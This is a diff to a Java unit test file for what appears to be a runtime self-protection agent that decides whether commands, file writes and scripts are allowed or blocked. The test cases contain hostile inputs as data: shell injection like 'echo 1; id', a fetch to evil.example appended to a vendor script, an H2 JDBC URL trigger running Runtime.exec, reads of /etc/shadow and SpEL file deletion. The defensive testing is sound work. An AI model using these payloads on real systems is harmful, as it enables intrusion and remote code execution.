@@ -30,6 +30,7 @@ import static org.junit.jupiter.api.Assertions.assertNull;
 
 import io.ohmyrasp.agent.core.UseFile.Kept;
 import java.util.List;
+import java.util.function.Supplier;
 import org.junit.jupiter.api.DisplayName;
 import org.junit.jupiter.api.Nested;
 import org.junit.jupiter.api.Test;
@@ -223,6 +224,8 @@ class JudgeTest {
     void whatTwoMessagesHaveInCommonByChanceSaysNothing() {
       // Nobody can explain this one, but it is not the peer's.
       assertEquals(Author.UNKNOWN, start("sh", "-c", "echo 1544; id").sends("message", "echo 1344; id").byPeer().judged().author());
+      // The byte before it was no length: the word goes on.
+      query(Language.XPATH, "//If/(Access|Expression)/self::BlockStatement").sends("message", ":Bloc").byPeer().isAllowed();
       sql("INSERT INTO t (id, name) VALUES (1, 'a')").sends("message", "(i").sends("message", "x)").sends("message", "ab, ").sends("message", "k('").byPeer().isAllowed();
       start("sh", "-c", "echo 1; id").sends("message", "1; id").writes("sh", "-c", "echo ").byPeer().isBlocked(Choice.COMMAND_GRAMMAR);
     }
@@ -257,7 +260,22 @@ class JudgeTest {
       // What two long texts have in common by chance says nothing, and what they do not have in common by chance does.
       String library = "function show(e) { this.message=e }\nfunction hide(e) { e.style.display='none' }\n".repeat(200);
       write("/srv/webapps/shop/js/vendor.js", library).sends("query", "kind=1&message=The+shop+is+closed").isAllowed();
-      write("/srv/webapps/shop/js/vendor.js", library + "fetch('//evil.example/')").sends("query", "kind=<1>;fetch('//evil.example/')<b>").isBlocked(Choice.WRITE_CODE);
+      write("/srv/webapps/shop/js/vendor.js", library + "fetch('//evil.example/')").sends("query", "<b>1</b>fetch('//evil.example/')<b>").isBlocked(Choice.WRITE_CODE);
+    }
+
+    @Test
+    void twoProgramsInOneLanguageHaveTheirIdiomsInCommon() {
+      String header = "\"use strict\";\nObject.defineProperty(exports, \"__esModule\", { value: true });\nclass Page {\n  constructor(options = {}) {\n";
+      String theirs = header + "    draw(options.points.map(point => point.x * 2).join(' '));\n".repeat(9);
+      String ours = header + "    for (const row of options.rows) sum += row.price;\n".repeat(9);
+      write("/work/build/reports/js/report.js", ours).sends("message", theirs).byPeer().isAllowed();
+      write("/srv/shop/js/report.js", ours).sends("form file", theirs).byStranger().isAllowed();
+      script(ours).sends("form file", theirs).byStranger().isAllowed();
+      // The program took a backslash out of what it was sent.
+      String shell = "var is = java.lang.Runtime.getRuntime().exec('id').getInputStream()\nshow(new java.util.Scanner(is).useDelimiter('\\A').next())";
+      String url = "jdbc:h2:mem:x;INIT=CREATE TRIGGER t AS $$//javascript\n" + shell.replace("\\", "\\\\") + "$$";
+      script("//javascript\n" + shell).sends("form url", url).isRecorded(Choice.WRITE_CODE);
+      script("//javascript\n" + shell).sends("form url", url).byStranger().isBlocked(Choice.WRITE_CODE);
     }
 
     @Test
@@ -598,6 +616,19 @@ class JudgeTest {
       read("/etc/shadow").interprets(Content.Kind.EXPRESSION, "read('/etc/shadow')").serving().isBlocked(Choice.READ_PRIVATE);
       // An application may live in a home directory.
       read("/root/shop/bin/../index.html").sends("path", "/index.html").isAllowed();
+    }
+
+    @Test
+    void anExpressionOfTheConfigurationMayHandleFiles() {
+      // Its engine calls a method of the file that the program handed it, and holds the name of none.
+      Supplier<Seen> delete = () -> write("/data/in/7.csv", Kept.NOT_KNOWN).through("jdk java.io.File.delete",
+          "!file org.springframework.expression.spel.support.ReflectiveMethodExecutor.execute").interprets(Content.Kind.EXPRESSION, "payload.delete()");
+      delete.get().isAllowed();
+      delete.get().serving().isRecorded(Choice.WRITE_ELSEWHERE);
+      delete.get().sends("query name", "payload.delete()").isBlocked(Choice.WRITE_ELSEWHERE);
+      delete.get().interprets(Content.Kind.SCRIPT, "f.delete()").sends("body", "f.delete()").isBlocked(Choice.WRITE_ELSEWHERE);
+      delete.get().interprets(Content.Kind.SCRIPT, "f.delete()").sends("body", "f.delete()").byUser().isRecorded(Choice.WRITE_ELSEWHERE);
+      delete.get().interprets(Content.Kind.OBJECTS, null).isBlocked(Choice.WRITE_ELSEWHERE);
     }
 
     @Test
@@ -1006,6 +1037,9 @@ class JudgeTest {
       Seen command = start("/opt/tools/bin/render", "7.svg").sends("body", "dGVzdA==");
       command.isRecorded(Choice.START_PROGRAM);
       command.byUser().isAllowed();
+      command.byPeer().isRecorded(Choice.START_PROGRAM);
+      // A build tool tells its own process on the same machine to start another one.
+      command.byPeer().fromHere().isAllowed();
       start("/opt/tools/bin/render", "7.svg").isAllowed();
       start("/opt/tools/bin/render", "7.svg").serving().writes("/opt/tools/bin/render").isAllowed();
       start("sh", "-c", "render 7.svg").serving().writes("sh", "-c", "render ").isAllowed();
